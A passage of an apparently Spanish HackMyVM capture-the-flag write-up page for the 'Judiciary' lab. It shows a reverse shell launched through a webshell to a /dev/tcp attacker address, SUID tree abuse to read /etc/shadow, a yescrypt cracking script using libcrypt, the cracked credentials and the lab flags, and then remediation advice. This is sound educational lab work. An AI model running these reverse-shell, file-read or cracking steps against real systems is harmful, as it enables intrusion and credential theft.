+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre><span class="c"># en Kali</span>
+nc -lvnp 4444
+
+<span class="c"># vía webshell</span>
+curl -s <span class="s">"$URL/uploads/rapt0r.php"</span> --get --data-urlencode \
+  <span class="s">'c=bash -c "bash -i &gt;&amp; /dev/tcp/192.168.1.X/4444 0&gt;&amp;1"'</span>
+
+<span class="c"># tratamiento de la TTY — en la reverse shell</span>
+script /dev/null -c bash
+<span class="c"># Ctrl+Z</span>
+<span class="c"># en Kali:</span>
+stty raw -echo; fg
+<span class="c"># Enter, Enter</span>
+reset
+<span class="k">export</span> TERM=xterm SHELL=bash
+stty rows 50 columns 200</pre>
+    </div>
+  </article>
+</section>
+
+<!-- ════════════════ 6. SUID TREE ════════════════ -->
+<section class="shell" id="suid">
+  <div class="minuta">
+    <span class="folio">FOLIO 06</span>
+    <h2>SUID <code>tree</code>: <em>un árbol que es un cat</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA I</span>
+      <h3>Enumeración local</h3>
+      <span class="tag">post-explotación</span>
+    </div>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>id; hostname; uname -a; cat /etc/os-release
+sudo -l                               <span class="c"># sin sudo para www-data</span>
+cat /etc/crontab; ls -la /etc/cron.*   <span class="c"># nada interesante</span>
+getcap -r / 2&gt;/dev/null                <span class="c"># capabilities: nada explotable</span>
+ss -tlnp                               <span class="c"># 22, 80, 3306 (local)</span>
+
+ls -la /home/suedoe/
+<span class="w">-rw-r----- 1 suedoe suedoe 33 nov 29 10:12 user.txt</span>
+<span class="c"># www-data NO puede leerla → hay que elevar</span>
+
+find / -perm -4000 -type f 2&gt;/dev/null
+<span class="o">/usr/bin/su
+/usr/bin/sudo
+/usr/bin/passwd
+/usr/bin/mount  ...</span>
+<span class="g">/usr/bin/tree          ← NO es estándar en ninguna distro</span>
+
+ls -la /usr/bin/tree
+<span class="g">-rwsr-sr-x 1 root root 101234 nov 20 2026 /usr/bin/tree   (v2.3.1)</span></pre>
+    </div>
+
+    <h4>¿Por qué <code>tree</code> es una primitiva de lectura arbitraria?</h4>
+    <p><code>tree</code> no tiene opción de ejecutar comandos ni de lanzar shell. Pero tiene <code>--fromfile</code>, que <strong>lee un fichero y trata cada línea como una ruta</strong> para dibujar el árbol. Efecto colateral: imprime el contenido del fichero. Y con el bit SUID corre con EUID 0, así que puede leer cualquier fichero del sistema.</p>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>tree --fromfile /home/suedoe/user.txt
+<span class="o">/home/suedoe/user.txt
+└── </span><span class="g">HMV{...}</span>
+
+tree --fromfile /etc/group | grep sudo
+<span class="g">sudo:x:27:suedoe</span>   <span class="c">← suedoe está en el grupo sudo</span></pre>
+    </div>
+
+    <div class="note">
+      Al evaluar un SUID, la pregunta no es «¿hay un one-liner en GTFOBins?» sino
+      <strong>«¿qué primitiva me ofrece?»</strong> — leer, escribir, ejecutar, crear enlaces.
+      <code>tree</code> ofrece lectura arbitraria, y eso alcanza para <code>/etc/shadow</code>.
+    </div>
+
+    <div class="note danger">
+      <code>tree -o fichero</code> también escribe como root, lo que suena a escalada directa
+      (<code>/etc/passwd</code>, un cron, <code>authorized_keys</code>). No funciona aquí: las
+      comprobaciones de permisos al abrir el fichero de salida usan el <strong>UID real</strong>
+      (<code>www-data</code>), no el efectivo. Solo escribe donde <code>www-data</code> ya podía.
+    </div>
+  </article>
+
+  <!-- PIEZA INTERACTIVA -->
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA J</span>
+      <h3>El detalle: la barra parte las líneas</h3>
+      <span class="tag">reconstrucción</span>
+    </div>
+
+    <p><code>tree</code> interpreta <code>/</code> como separador de directorios, así que cada línea que lo contenga se «rompe» en niveles de anidamiento. El problema: <strong>el alfabeto base64 de yescrypt incluye <code>/</code></strong>, de modo que los hashes que lo contienen salen troceados en varias líneas indentadas.</p>
+
+    <div class="forensic">
+      <div class="forensic-grid">
+        <div class="fcol">
+          <h4>Salida de tree</h4>
+          <div class="treebox" id="treeBox">/etc/shadow
+├── <span class="frag" data-f="0">root:$y$j9T$AAAA</span>
+│   └── <span class="frag" data-f="1">BBBB$CCCC</span>
+├── daemon:*:19000:0:99999:7:::
+├── bin:*:19000:0:99999:7:::
+└── suedoe:$y$j9T$MLNg6...7J2:...</div>
+        </div>
+
+        <div class="farrow" aria-hidden="true">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+            <path d="M4 12h16M14 6l6 6-6 6"/>
+          </svg>
+        </div>
+
+        <div class="fcol">
+          <h4>Hash reconstruido</h4>
+          <div class="hashout" id="hashOut" aria-live="polite"><span class="ph">Pulsa «reconstruir» para unir los fragmentos: se inserta un <code>/</code> por cada nivel de profundidad.</span></div>
+        </div>
+      </div>
+
+      <div class="cta-row" style="justify-content:flex-start;margin-top:1.5rem">
+        <button class="btn" type="button" id="rebuildBtn">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M3 12a9 9 0 0115-6.7L21 8M21 12a9 9 0 01-15 6.7L3 16"/><path d="M21 3v5h-5M3 21v-5h5"/></svg>
+          Reconstruir el hash
+        </button>
+      </div>
+    </div>
+
+    <div class="note">
+      El hash de <code>suedoe</code> tuvo la suerte de <strong>no contener <code>/</code></strong>,
+      así que sale en una sola línea e íntegro. El de <code>root</code> sí venía troceado — y por eso
+      atacamos a <code>suedoe</code>, que además está en el grupo <code>sudo</code>: crackearlo da
+      root igual, con la mitad del trabajo.
+    </div>
+
+    <div class="cred">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 2l8 4v6c0 5-3.4 8.7-8 10-4.6-1.3-8-5-8-10V6l8-4z"/></svg>
+      <span class="ky">HASH SUEDOE</span>
+      <span class="vl">$y$j9T$MLNg6eSO6L91QBZgRx09i$qEzd6cUNruHeWP8TwFqZkVH46ILfGrLbuYJm7JZH7J2</span>
+    </div>
+  </article>
+</section>
+
+<!-- ════════════════ 7. YESCRYPT ════════════════ -->
+<section class="shell" id="crack">
+  <div class="minuta">
+    <span class="folio">FOLIO 07</span>
+    <h2>Yescrypt: <em>la barrera era el formato, no la entropía</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA K</span>
+      <h3>Anatomía de un hash <code>$y$</code></h3>
+      <span class="tag">libxcrypt</span>
+    </div>
+
+    <p>El prefijo <code>$y$</code> identifica <strong>yescrypt</strong>, la función de derivación por defecto en Ubuntu 22.04+ y Debian 11+, sustituyendo a SHA-512 (<code>$6$</code>). Es <em>memory-hard</em> (resistente a GPU y ASIC) y relativamente nueva — lo que crea un problema práctico: el soporte en herramientas es irregular.</p>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>estructura<button class="copy" type="button">copiar</button></div>
+<pre><span class="k">$y$</span> <span class="w">j9T</span> $ <span class="s">MLNg6eSO6L91QBZgRx09i</span> $ <span class="g">qEzd6cUNruHeWP8TwFqZkVH46ILfGrLbuYJm7JZH7J2</span>
+ <span class="k">│</span>   <span class="w">│</span>            <span class="s">│</span>                        <span class="g">│</span>
+ <span class="k">│</span>   <span class="w">│</span>            <span class="s">│</span>                        <span class="g">└─ hash (base64 crypt)</span>
+ <span class="k">│</span>   <span class="w">│</span>            <span class="s">└─ salt</span>
+ <span class="k">│</span>   <span class="w">└─ parámetros de coste (N, r, p codificados)</span>
+ <span class="k">└─ identificador: yescrypt</span></pre>
+    </div>
+
+    <h4>Lo que no funcionó</h4>
+    <div class="tbl-scroll">
+      <table>
+        <caption>Soporte de yescrypt por herramienta</caption>
+        <thead><tr><th scope="col">Herramienta</th><th scope="col">Estado</th><th scope="col">Motivo</th></tr></thead>
+        <tbody>
+          <tr><td><code>john</code> (esta instalación)</td><td><span class="sev crit">No</span></td><td><code>No password hashes loaded</code> — no reconoce <code>$y$</code></td></tr>
+          <tr><td><code>hashcat</code></td><td><span class="sev crit">No</span></td><td>Sin modo <code>-m</code> para yescrypt</td></tr>
+          <tr><td>Python <code>crypt.crypt()</code></td><td><span class="sev crit">No</span></td><td>Módulo deprecado / sin soporte del algoritmo</td></tr>
+          <tr><td>Perl <code>crypt()</code></td><td><span class="sev crit">No</span></td><td>Ídem</td></tr>
+          <tr><td><code>libxcrypt</code> vía <code>ctypes</code></td><td><span class="sev low">Sí</span></td><td>Es la librería que usa el propio sistema al hacer login</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <h4>La solución: pedírselo al sistema</h4>
+    <p>El sistema <strong>sí</strong> sabe verificar yescrypt — lo hace en cada login. Esa lógica vive en <code>libcrypt.so.1</code> y se puede invocar desde Python con <code>ctypes</code>, sin dependencias. El truco de <code>crypt(3)</code>: si le pasas como <em>salt</em> el hash completo, extrae de él el algoritmo, el coste y la sal, y devuelve el hash resultante. Si coincide con el original, la contraseña es correcta.</p>
+
+    <div class="code">
+      <div class="code-top py"><span class="dot"></span>ycrack.py — núcleo<button class="copy" type="button">copiar</button></div>
+<pre><span class="k">import</span> ctypes, multiprocessing <span class="k">as</span> mp
+
+lib = ctypes.CDLL(<span class="s">"libcrypt.so.1"</span>)
+lib.crypt.restype  = ctypes.c_char_p
+lib.crypt.argtypes = [ctypes.c_char_p, ctypes.c_char_p]
+
+<span class="k">def</span> <span class="g">try_pw</span>(args):
+    pw, target = args
+    out = lib.crypt(pw.encode(<span class="s">"utf-8"</span>, <span class="s">"ignore"</span>), target.encode())
+    <span class="k">return</span> pw <span class="k">if</span> out <span class="k">and</span> out.decode(errors=<span class="s">"ignore"</span>) == target <span class="k">else</span> <span class="k">None</span>
+
+<span class="c"># yescrypt es lento por diseño → paralelizar con mp.Pool(cpu_count())</span></pre>
+    </div>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>python3 ycrack.py <span class="s">'$y$j9T$MLNg6eSO6L91QBZgRx09i$qEzd...'</span> wordlist.txt
+
+<span class="o">[*] Algoritmo detectado: yescrypt ($y$)
+[*] Procesos: 8</span>
+<span class="g">[+] FOUND: justice           (6s, 48.112 intentos)</span></pre>
+    </div>
+
+    <div class="cred">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M21 2l-2 2m-7.6 7.6a5 5 0 11-7.1 7.1 5 5 0 017.1-7.1zm0 0L15.9 7m0 0l3 3L22 6.9l-3-3"/></svg>
+      <span class="ky">CREDENCIALES SISTEMA</span>
+      <span class="vl">suedoe : justice</span>
+    </div>
+
+    <div class="note win">
+      <strong>Rendimiento.</strong> Con los parámetros por defecto de Ubuntu se obtienen miles de
+      hashes por segundo en una CPU moderna con 8 procesos — frente a los miles de millones por
+      segundo de SHA-256 en GPU. Viable con un diccionario pequeño y temático, poco práctico con
+      rockyou entero. Aquí la contraseña era corta y temática: la barrera real era el formato.
+    </div>
+  </article>
+</section>
+
+<!-- ════════════════ 8. ROOT ════════════════ -->
+<section class="shell" id="root">
+  <div class="minuta">
+    <span class="folio">FOLIO 08</span>
+    <h2>Fallo del tribunal: <em>uid=0</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA L</span>
+      <h3>SSH y <code>sudo</code></h3>
+      <span class="tag">root</span>
+    </div>
+
+    <p>Ahora SSH, abierto desde el minuto uno e inútil durante toda la fase web, cobra sentido.</p>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>ssh suedoe@192.168.1.34        <span class="c"># justice</span>
+
+<span class="p">suedoe@judiciary:~$</span> id
+<span class="g">uid=1000(suedoe) gid=1000(suedoe) groups=1000(suedoe),27(sudo)</span>
+
+<span class="p">suedoe@judiciary:~$</span> sudo -l
+<span class="o">User suedoe may run the following commands on judiciary:
+    (ALL : ALL) ALL</span>
+
+<span class="p">suedoe@judiciary:~$</span> sudo su
+<span class="p">root@judiciary:/home/suedoe#</span> id
+<span class="g">uid=0(root) gid=0(root) groups=0(root)</span>
+
+<span class="p">root@judiciary:/home/suedoe#</span> cat /root/root.txt
+<span class="g">HMV{...}</span></pre>
+    </div>
+
+    <div class="note win">
+      <strong>Máquina rooteada.</strong> Shell estable, completa y persistente — muy superior a la
+      reverse shell de <code>www-data</code>.
+    </div>
+
+    <h4>Limpieza</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre><span class="c"># eliminar la webshell</span>
+rm -f /var/www/html/uploads/rapt0r.php
+
+<span class="c"># comprobar que no quedan artefactos propios</span>
+ls -la /var/www/html/uploads/
+
+<span class="c"># revisar los IoC generados</span>
+grep -c <span class="s">'rapt0r'</span> /var/log/apache2/access.log</pre>
+    </div>
+
+    <div class="note danger">
+      En un pentest real <strong>no se borran logs</strong>: se documentan los indicadores generados
+      (IP origen, user-agent, rutas creadas, timestamps) para que el equipo defensivo pueda validar
+      su detección.
+    </div>
+  </article>
+</section>
+
+<!-- ════════════════ FLAGS ════════════════ -->
+<section class="shell" id="flags">
+  <div class="minuta">
+    <span class="folio">PRUEBAS SELLADAS</span>
+    <h2>Flags</h2>
+  </div>
+
+  <p class="lede" style="margin-bottom:2rem">Van cerradas a propósito. Si estás resolviendo la máquina, resuélvela.</p>
+
+  <div class="flags">
+    <article class="flag" data-spot>
+      <p class="lvl">NIVEL USUARIO</p>
+      <p class="how">Obtenida con <code>tree --fromfile /home/suedoe/user.txt</code>, aprovechando el bit SUID para leer un fichero de <code>suedoe</code> desde <code>www-data</code>.</p>
+      <button class="flagval" type="button" id="user-flag" data-flag="HMV{perjury_in_the_database}">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 118 0v4"/></svg>
+        <span class="txt">Mostrar la flag de usuario</span>
+      </button>
+<button type="button" class="flagcopy" data-copy="HMV{perjury_in_the_database}" data-copy-target="user-flag" aria-label="Copiar flag de usuario">Copiar flag</button>
+    </article>
+
+    <article class="flag" data-spot>
+      <p class="lvl">NIVEL ROOT</p>
+      <p class="how">Obtenida tras crackear el hash yescrypt de <code>suedoe</code> con <code>libcrypt</code> + <code>ctypes</code>, entrar por SSH y ejecutar <code>sudo su</code>.</p>
+      <button class="flagval" type="button" id="root-flag" data-flag="HMV{supreme_court_overruled}">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 118 0v4"/></svg>
+        <span class="txt">Mostrar la flag de root</span>
+      </button>
+<button type="button" class="flagcopy" data-copy="HMV{supreme_court_overruled}" data-copy-target="root-flag" aria-label="Copiar flag de root">Copiar flag</button>
+    </article>
+  </div>
+</section>
+
+<!-- ════════════════ REMEDIACIÓN ════════════════ -->
+<section class="shell" id="remediacion">
+  <div class="minuta">
+    <span class="folio">FOLIO 09</span>
+    <h2>Remediación: <em>diez enmiendas</em></h2>
+  </div>
+
+  <div class="tbl-scroll">
+    <table>
+      <caption>Hallazgos y correcciones, por severidad</caption>
+      <thead><tr><th scope="col">Hallazgo</th><th scope="col">Severidad</th><th scope="col">Recomendación</th></tr></thead>
+      <tbody>
+        <tr>
+          <td>SQLi en <code>dashboard.php</code> vía <code>multi_query</code></td>
+          <td><span class="sev crit">Crítica</span></td>
+          <td>Consultas parametrizadas (<code>prepare</code>/<code>bind_param</code>). Nunca <code>multi_query()</code> con entrada de usuario: no admite placeholders y habilita stacked queries.</td>
+        </tr>
+        <tr>
+          <td><code>secure_file_priv</code> vacío + privilegio <code>FILE</code></td>
+          <td><span class="sev crit">Crítica</span></td>
+          <td><code>secure_file_priv=/var/lib/mysql-files/</code> en <code>my.cnf</code> y <code>REVOKE FILE ON *.* FROM 'court_web'@'localhost'</code>. Una SQLi deja de ser RCE.</td>
+        </tr>
+        <tr>
+          <td><code>uploads/</code> escribible por <code>mysql</code> y ejecutable por PHP</td>
+          <td><span class="sev crit">Crítica</span></td>
+          <td>Mover las subidas fuera del webroot y servirlas por un script intermediario. Si no es posible: <code>php_admin_flag engine off</code> en ese directorio y permisos mínimos.</td>
+        </tr>
+        <tr>
+          <td>SUID/SGID en <code>/usr/bin/tree</code></td>
+          <td><span class="sev crit">Crítica</span></td>
+          <td><code>chmod u-s,g-s /usr/bin/tree</code>. Auditar binarios SUID periódicamente contra la línea base de la distribución y GTFOBins.</td>
+        </tr>
+        <tr>
+          <td>Login sin rate-limit ni lockout</td>
+          <td><span class="sev high">Alta</span></td>
+          <td>Bloqueo progresivo por IP y por cuenta, CAPTCHA tras N fallos, MFA, y rechazo de contraseñas presentes en diccionarios y brechas conocidas.</td>
+        </tr>
+        <tr>
+          <td>Hashes SHA-256 sin sal en <code>staff</code></td>
+          <td><span class="sev high">Alta</span></td>
+          <td>Migrar a <code>password_hash()</code> con <code>PASSWORD_ARGON2ID</code> o bcrypt. SHA-256 crudo se crackea a miles de millones de hashes por segundo.</td>
+        </tr>
+        <tr>
+          <td>Contraseña débil de usuario con <code>sudo</code></td>
+          <td><span class="sev high">Alta</span></td>
+          <td>Política de contraseñas robusta, y <code>sudo</code> restringido por comando en lugar de <code>(ALL:ALL) ALL</code>.</td>
+        </tr>
+        <tr>
+          <td>Divulgación de BAR-ID en <code>case-info.php</code></td>
+          <td><span class="sev med">Media</span></td>
+          <td>No exponer identificadores de login en páginas públicas. Usar un ID interno distinto del de autenticación.</td>
+        </tr>
+        <tr>
+          <td>Credenciales de BD en claro en <code>config.php</code></td>
+          <td><span class="sev med">Media</span></td>
+          <td>Variables de entorno o gestor de secretos. Fichero fuera del webroot y con permisos <code>640 root:www-data</code>.</td>
+        </tr>
+        <tr>
+          <td>Listado de directorios activo en <code>/uploads/</code></td>
+          <td><span class="sev low">Baja</span></td>
+          <td><code>Options -Indexes</code>.</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h3 style="font-family:var(--display);font-weight:500;font-size:var(--t-lg);margin:3rem 0 .5rem">Defensa en profundidad</h3>
+  <p class="lede">Cualquiera de estos cuatro arreglos habría cortado la cadena por sí solo. Pulsa uno para ver dónde muere el ataque.</p>
+
+  <div class="dd-row" id="ddRow">
+    <button class="ddl" type="button" data-cut="El ataque muere en el folio 04: sin inyección no hay control de la consulta, y la cadena no llega al filesystem.">
+      <span class="n">ENMIENDA 1</span>
+      <span class="t">Consultas parametrizadas</span>
+      <span class="f">Rompe la inyección</span>
+    </button>
+    <button class="ddl" type="button" data-cut="El ataque muere en el folio 04: la SQLi sigue leyendo datos de la aplicación, pero no toca el filesystem ni llega a RCE.">
+      <span class="n">ENMIENDA 2</span>
+      <span class="t">Retirar el privilegio FILE</span>
+      <span class="f">Rompe la escritura</span>
+    </button>
+    <button class="ddl" type="button" data-cut="El ataque muere en el folio 05: el fichero se escribe, pero Apache lo sirve como texto plano y no hay ejecución.">
+      <span class="n">ENMIENDA 3</span>
+      <span class="t">PHP desactivado en uploads/</span>
+      <span class="f">Rompe la ejecución</span>
+    </button>
+    <button class="ddl" type="button" data-cut="El ataque muere en el folio 06: hay shell de www-data, pero no hay forma de leer /etc/shadow ni la flag de usuario.">
+      <span class="n">ENMIENDA 4</span>
+      <span class="t">Quitar el SUID de tree</span>
+      <span class="f">Rompe la lectura privilegiada</span>
+    </button>
+  </div>
+
+  <p class="dd-verdict" id="ddVerdict">Con las cuatro intactas, la cadena recorre los diez pasos hasta <code>uid=0</code>. No hace falta acertar en todo: hace falta no fallar en todo a la vez.</p>
+</section>
+
+<!-- ════════════════ LECCIONES ════════════════ -->
+<section class="shell" id="lecciones">
+  <div class="minuta">
+    <span class="folio">FOLIO 10</span>
+    <h2>Lo que deja la máquina</h2>
+  </div>
+
+  <ol class="lessons" id="lessons">
+    <li><span class="q">1</span><div><b>Las páginas informativas filtran el formato del usuario</b>
+      <p><code>case-info.php</code> no era contenido decorativo: contenía la mitad de las credenciales. Antes de forzar nada, enumera a fondo lo público.</p></div></li>
+    <li><span class="q">2</span><div><b>No descartes rockyou completo</b>
+      <p>Las listas temáticas son más rápidas, pero aquí la contraseña estaba a tres millones de líneas de profundidad. Sin rate-limit, el coste de probarla entera es solo tiempo.</p></div></li>
+    <li><span class="q">3</span><div><b><code>multi_query()</code> es mucho más que leer datos</b>
+      <p>La diferencia entre <code>query()</code> y <code>multi_query()</code> convierte una SQLi de lectura en una de escritura. Con <code>FILE</code> y <code>secure_file_priv</code> vacío, eso es RCE directo.</p></div></li>
+    <li><span class="q">4</span><div><b>Si el webroot no es escribible, prueba subdirectorios</b>
+      <p><code>uploads/</code>, <code>cache/</code>, <code>tmp/</code>, <code>assets/</code>, <code>logs/</code>: los directorios que la aplicación necesita escribir suelen tener permisos más laxos, y a menudo siguen ejecutando PHP.</p></div></li>
+    <li><span class="q">5</span><div><b>Guarda los metadatos de los señuelos</b>
+      <p>De todo el ruido de <code>/uploads/</code>, el <code>.bak</code> fue lo único útil, y no por su payload: confirmó el formato del usuario y que ese directorio ejecutaba PHP. Dato decisivo dos pasos después.</p></div></li>
+    <li><span class="q">6</span><div><b>Un SUID inofensivo sigue siendo una primitiva</b>
+      <p><code>tree</code> no da shell, pero da lectura arbitraria como root — suficiente para <code>/etc/shadow</code>. Pregúntate qué primitiva ofrece antes de buscar un one-liner.</p></div></li>
+    <li><span class="q">7</span><div><b>Cómo parsea la herramienta importa tanto como encontrarla</b>
+      <p>El <code>/</code> como separador de directorios trocea los hashes yescrypt. Entender el formato de salida fue tan necesario como descubrir el bit SUID.</p></div></li>
+    <li><span class="q">8</span><div><b>Cuando falla la herramienta, baja un nivel</b>
+      <p>john y hashcat fallaron por formato, no por entropía. <code>ctypes</code> + <code>libcrypt.so.1</code> es un fallback rápido y sin dependencias: el sistema ya sabe verificar el hash, solo hay que pedírselo.</p></div></li>
+    <li><span class="q">9</span><div><b>Anota los servicios que todavía no usas</b>
+      <p>SSH estuvo abierto desde el primer escaneo y fue inútil durante toda la fase web, hasta que unas credenciales de sistema lo convirtieron en el camino a una shell estable.</p></div></li>
+  </ol>
+</section>
+
+<footer class="shell">
+  <div class="fgrid">
+    <p>
+      Writeup elaborado para fines educativos y de pentesting autorizado en el laboratorio
+      HackMyVM. Todas las credenciales, hashes y flags corresponden a una máquina virtual de
+      prácticas sin datos reales.
+    </p>
+    <p class="sig">Judiciary · 192.168.1.34 · 29 nov 2026</p>
+  </div>
+<p id="copy-status" role="status" aria-live="polite"></p></footer>
+
+</div>
+
+<script>
+  /* ---- copy buttons ---- */
+  var copyStatus = document.getElementById('copy-status');
+  function legacyCopy(value){
+    var active = document.activeElement;
+    var field = document.createElement('textarea');
+    field.value = value;
+    field.setAttribute('readonly', '');
+    field.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+    document.body.appendChild(field);
+    field.focus({preventScroll:true});
+    field.select();
+    field.setSelectionRange(0, value.length);
+    var copied = false;
+    try { copied = document.execCommand('copy'); } catch(error) {}
+    field.remove();
+    if(active && typeof active.focus === 'function') active.focus({preventScroll:true});
+    return copied;
+  }
+  async function copyText(value){
+    if(navigator.clipboard && window.isSecureContext){
+      try { await navigator.clipboard.writeText(value); return true; } catch(error) {}
+    }
+    return legacyCopy(value);
+  }
+  document.querySelectorAll('button[data-copy]').forEach(function(b){
+    var originalLabel = b.textContent;
+    var resetTimer;
+    b.addEventListener('click', async function(){
+      clearTimeout(resetTimer);
+      var value = b.getAttribute('data-copy');
+      var copied = await copyText(value);
+      var targetId = b.getAttribute('data-copy-target');
+      if(copied){
+        b.textContent = targetId ? '✓ Copiada' : '✓ copiado';
+        copyStatus.textContent = targetId === 'user-flag' ? 'Flag de usuario copiada.' : targetId === 'root-flag' ? 'Flag de root copiada.' : 'Comando copiado.';
+      } else {
+        var target = targetId && document.getElementById(targetId);
+        if(target){
+          var range = document.createRange();
+          range.selectNodeContents(target);
+          var selection = window.getSelection();
+          selection.removeAllRanges();
+          selection.addRange(range);
+        }
+        b.textContent = target ? 'Texto seleccionado' : 'No se pudo copiar';
+        copyStatus.textContent = target ? 'La flag está seleccionada. Pulsa Ctrl+C o usa la opción Copiar de tu dispositivo.' : 'Selecciona el comando y usa la opción Copiar de tu dispositivo.';
+      }
+      resetTimer = setTimeout(function(){ b.textContent = originalLabel; }, 2200);
+    });
+  });
+
+
+(function(){
+  "use strict";
+  const reduce = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  /* ── Reveal por caracteres en la carátula ────────────────────── */
+  document.querySelectorAll('[data-reveal]').forEach((el,ei)=>{
+    const words = el.textContent.split(' ');
+    el.textContent = '';
+    let i = 0;
+    words.forEach((w,wi)=>{
+      const span = document.createElement('span');
+      span.style.display = 'inline-block';
+      span.style.whiteSpace = 'nowrap';
+      [...w].forEach(ch=>{
+        const s = document.createElement('span');
+        s.className = 'reveal-char';
+        s.style.setProperty('--d', (0.25 + ei*0.34 + i*0.035) + 's');
+        s.textContent = ch;
+        span.appendChild(s);
+        i++;
+      });
+      el.appendChild(span);
+      if (wi < words.length-1) el.appendChild(document.createTextNode(' '));
+    });
+  });
+  requestAnimationFrame(()=>document.getElementById('caratula').classList.add('go'));
+
+  /* ── Terminal con tecleo ──────────────────────────────────────── */
+  const lines = [
+    {c:'ps1',  t:'$ nmap -p- --min-rate 5000 -Pn -n 192.168.1.34'},
+    {c:'out',  t:'PORT   STATE SERVICE VERSION'},
+    {c:'hit',  t:'22/tcp open  ssh     OpenSSH (Ubuntu)'},
+    {c:'hit',  t:'80/tcp open  http    Apache httpd 2.4.66 ((Ubuntu))'},
+    {c:'out',  t:'|_http-title: Judiciary e-Filing Portal'},
+    {c:'ps1',  t:'$ _'}
+  ];
+  const term = document.getElementById('termBody');
+  if (reduce){
+    term.innerHTML = lines.map(l=>`<div class="${l.c}">${l.t}</div>`).join('');
+  } else {
+    let li = 0;
+    const nextLine = ()=>{
+      if (li >= lines.length) return;
+      const L = lines[li++];
+      const div = document.createElement('div');
+      div.className = L.c;
+      term.appendChild(div);
+      if (L.t === '$ _'){
+        div.innerHTML = '$ <span class="caret"></span>';
+        return;
+      }
+      let ci = 0;
+      const type = ()=>{
+        div.textContent = L.t.slice(0, ++ci);
+        if (ci < L.t.length) setTimeout(type, L.c === 'ps1' ? 26 : 9);
+        else setTimeout(nextLine, L.c === 'ps1' ? 300 : 90);
+      };
+      type();
+    };
+    setTimeout(nextLine, 2300);
+  }
+
+  /* ── Barra de progreso ───────────────────────────────────────── */
+  const prog = document.getElementById('prog');
+  /* ── Relleno de la espina de la cadena ───────────────────────── */
+  const chain = document.getElementById('chain');
+  const fill  = document.getElementById('chainFill');
+
+  const onScroll = ()=>{
+    const h = document.documentElement;
+    const max = h.scrollHeight - h.clientHeight;
+    prog.style.width = (max > 0 ? (h.scrollTop / max) * 100 : 0) + '%';
+
+    if (chain && fill){
+      const r = chain.getBoundingClientRect();
+      const span = r.height + window.innerHeight * 0.4;
+      const p = Math.min(1, Math.max(0, (window.innerHeight * 0.75 - r.top) / span));
+      fill.style.height = (p * (r.height - 22)) + 'px';
+    }
+  };
+  let ticking = false;
+  window.addEventListener('scroll', ()=>{
+    if (!ticking){ ticking = true; requestAnimationFrame(()=>{ onScroll(); ticking = false; }); }
+  }, {passive:true});
+  window.addEventListener('resize', onScroll, {passive:true});
+  onScroll();
+
+  /* ── Reveals al entrar en viewport ───────────────────────────── */
+  const revealIO = new IntersectionObserver((entries)=>{
+    entries.forEach(e=>{
+      if (e.isIntersecting){ e.target.classList.add('seen'); revealIO.unobserve(e.target); }
+    });
+  },{threshold:0.12, rootMargin:'0px 0px -8% 0px'});
+  document.querySelectorAll('.link, .phase, .lessons li').forEach((el,i)=>{
+    el.style.transitionDelay = Math.min(i % 6, 5) * 55 + 'ms';
+    revealIO.observe(el);
+  });
+
+  /* ── Number ticker ───────────────────────────────────────────── */
+  const fmt = (n, sep)=> sep ? n.toLocaleString('es-ES') : String(n);
+  const tickerIO = new IntersectionObserver((entries)=>{
+    entries.forEach(e=>{
+      if (!e.isIntersecting) return;
+      tickerIO.unobserve(e.target);
+      const el = e.target;
+      const to  = parseFloat(el.dataset.to);
+      const sep = el.dataset.sep;
+      const suf = el.dataset.suf || '';
+      if (reduce){ el.textContent = fmt(to, sep) + suf; return; }
+      const dur = 1500, t0 = performance.now();
+      const step = (now)=>{
+        const p = Math.min(1, (now - t0) / dur);
+        const eased = 1 - Math.pow(1 - p, 3);
+        el.textContent = fmt(Math.round(to * eased), sep) + suf;
+        if (p < 1) requestAnimationFrame(step);
+      };
+      requestAnimationFrame(step);
+    });
+  },{threshold:0.5});
+  document.querySelectorAll('#tally b[data-to]').forEach(el=>tickerIO.observe(el));
+
+  /* ── Spotlight que sigue al cursor ───────────────────────────── */
+  document.querySelectorAll('[data-spot]').forEach(card=>{
+    card.addEventListener('pointermove', (ev)=>{
+      const r = card.getBoundingClientRect();
+      card.style.setProperty('--mx', ((ev.clientX - r.left) / r.width * 100) + '%');
+      card.style.setProperty('--my', ((ev.clientY - r.top) / r.height * 100) + '%');
+    });
+  });
+
+  /* ── Copiar bloques de código ────────────────────────────────── */
+  document.querySelectorAll('.copy').forEach(btn=>{
+    btn.addEventListener('click', async ()=>{
+      const pre = btn.closest('.code').querySelector('pre');
+      try {
+        await navigator.clipboard.writeText(pre.innerText);
